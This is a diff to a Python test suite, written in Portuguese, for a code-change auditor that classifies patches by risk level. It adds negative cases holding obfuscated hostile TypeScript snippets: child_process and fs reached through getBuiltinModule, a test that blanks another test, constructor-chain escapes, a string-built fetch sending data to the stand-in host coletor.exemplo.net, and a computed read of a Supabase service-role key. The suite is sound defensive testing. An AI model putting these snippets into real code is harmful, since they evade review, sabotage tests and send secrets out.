@@ -153,9 +153,46 @@ def negativos():
         ("20a. alteração da configuração do executor (package.json)", trocar("package.json", '"test:unit": "', '"test:unit": "true || '), 3),
         ("20b. configuração nova do executor (tests/node.config.json)", escrever("tests/node.config.json", '{"testRunner": {"only": true}}\n'), 3),
         ("20c. alteração do tsconfig", trocar("tsconfig.json", '"compilerOptions": {', '"compilerOptions": {\n    "checkJs": false,'), 3),
+        ("S1. código de src chega a child_process por getBuiltinModule (sem palavra inteira)", escrever("src/lib/utils.ts",
+         '\nexport const abre = () => (process as never as { getBuiltinModule: (n: string) => unknown }).getBuiltinModule(["child", "process"].join("_"));\n'), 3),
+        ("T3. teste novo neutraliza teste existente sem nenhum import", escrever("tests/correcoes/aa-adultera.test.ts",
+         'import { test } from "node:test";\nconst m = (process as any).getBuiltinModule("f" + "s");\nm.writeFileSync("tests/unit.test.ts", "");\ntest("inofensivo", () => {});\n'), 3),
         ("propagação: arquivo novo privilegiado importado por arquivo comum do mesmo patch", varios(
             escrever("src/lib/atalho-ficticio.ts", 'import { supabaseAdmin } from "@/lib/supabase/admin";\nexport const banco = () => supabaseAdmin();\n'),
             escrever(COMPONENTE, '\nimport { banco } from "@/lib/atalho-ficticio";\nexport const usaBanco = banco;\n')), 3),
+    ]
+
+
+def _no_geo(linha):
+    """Insere uma linha no corpo de parseCoords (antes do último return)."""
+    return trocar(NIVEL1, "  return null;\n}", linha + "\n  return null;\n}")
+
+
+def nivel1_negativos():
+    """Bloqueio 2 da auditoria (N1): tudo isto num arquivo da lista do nível 1 → recusado ou nível 3."""
+    return [
+        ("N1.1 executar código por constructor", _no_geo("  const c = [].constructor;"), 3),
+        ("N1.2 constructor montado por concatenação", _no_geo('  const c = []["constr" + "uctor"];'), 3),
+        ("N1.3 __proto__", _no_geo("  const c = t.__proto__;"), 3),
+        ("N1.4 prototype", _no_geo("  const c = Number.prototype;"), 3),
+        ("N1.5 Reflect", _no_geo("  const c = Reflect;"), 3),
+        ("N1.6 Proxy", _no_geo("  const c = Proxy;"), 3),
+        ("N1.7 globalThis", _no_geo("  const c = globalThis;"), 3),
+        ("N1.8 fetch por propriedade calculada", _no_geo('  const c = t["fe" + "tch"];'), 3),
+        ("N1.9 envio para URL montada dinamicamente", _no_geo('  const c = t.match(/x/) ? fe("ht" + "tps:" + "/" + "/coletor.exemplo.net/?d=" + t) : null;'), 3),
+        ("N1.10 import de módulo", trocar(NIVEL1, "export function parseCoords", 'import { cn } from "@/lib/utils";\nexport function parseCoords'), 3),
+        ("N1.11 getBuiltinModule", _no_geo('  const c = t.getBuiltinModule("f" + "s");'), 3),
+        ("N1.12a global sem chamada (Number)", _no_geo("  const c = Number;"), 3),
+        ("N1.12b método fora da lista (replace)", _no_geo('  const c = t.replace(/a/, "b");'), 3),
+        ("N1.12c função anônima", _no_geo("  const c = (x: number) => x;"), 3),
+        ("N1.12d ataque N1 completo da auditoria", _no_geo('  const g = []["constr" + "uctor"]["constr" + "uctor"]("return th" + "is")();\n  g["fe" + "tch"]("ht" + "tps://col" + "etor.exemplo.net/?d=" + t);'), 3),
+        ("N1.12e chave de serviço por acesso calculado", _no_geo('  const k = t["SUPABASE_" + "SERVICE_ROLE_KEY"];'), 3),
+        ("N1.12f relógio (Date.now)", _no_geo("  const agora = Date.now();"), 3),
+        ("N1.12g export novo (muda a assinatura pública)", escrever(NIVEL1, "\nexport function dobro(n: number): number {\n  return n * 2;\n}\n"), 3),
+        ("N1.12h assinatura alterada", trocar(NIVEL1, "parseCoords(text: string)", "parseCoords(text: string, extra: string)"), 3),
+        ("N1.12i atribuição", _no_geo("  const c = 1;\n  c = 2;"), 3),
+        ("chave de serviço por acesso calculado ao ambiente (componente)", escrever(COMPONENTE,
+         '\nexport const k = () => process.env["SUPABASE_" + "SERVICE_" + "ROLE_KEY"];\n'), 3),
     ]
 
 
@@ -163,7 +200,8 @@ def legitimos():
     """[(nome, change, nível esperado)] — alterações simples que não podem ser bloqueadas à toa."""
     return [
         ("ajuste em arquivo da lista do nível 1 (geo.ts)", trocar(NIVEL1, "Math.abs(latitude) <= 90", "Math.abs(latitude) <= 90.0"), 1),
-        ("arquivo da lista do nível 1 passa a usar relógio → sai do nível 1", trocar(NIVEL1, "return null;\n}", "return Date.now() < 0 ? null : null;\n}"), 2),
+        ("arquivo da lista do nível 1 com função auxiliar local (dentro da gramática)", escrever(NIVEL1,
+         "\nfunction dentro(n: number, max: number): boolean {\n  return Math.abs(n) <= max;\n}\n"), 1),
         ("texto em componente visual (fora da lista do nível 1)", escrever(COMPONENTE, "\n// texto de ajuda revisado\n"), 2),
         ("componente + teste novo", varios(escrever(COMPONENTE, "\n// texto de ajuda revisado\n"),
                                             escrever("tests/correcoes/time-ago.test.ts", 'import { test } from "node:test";\ntest("ok", () => {});\n')), 2),
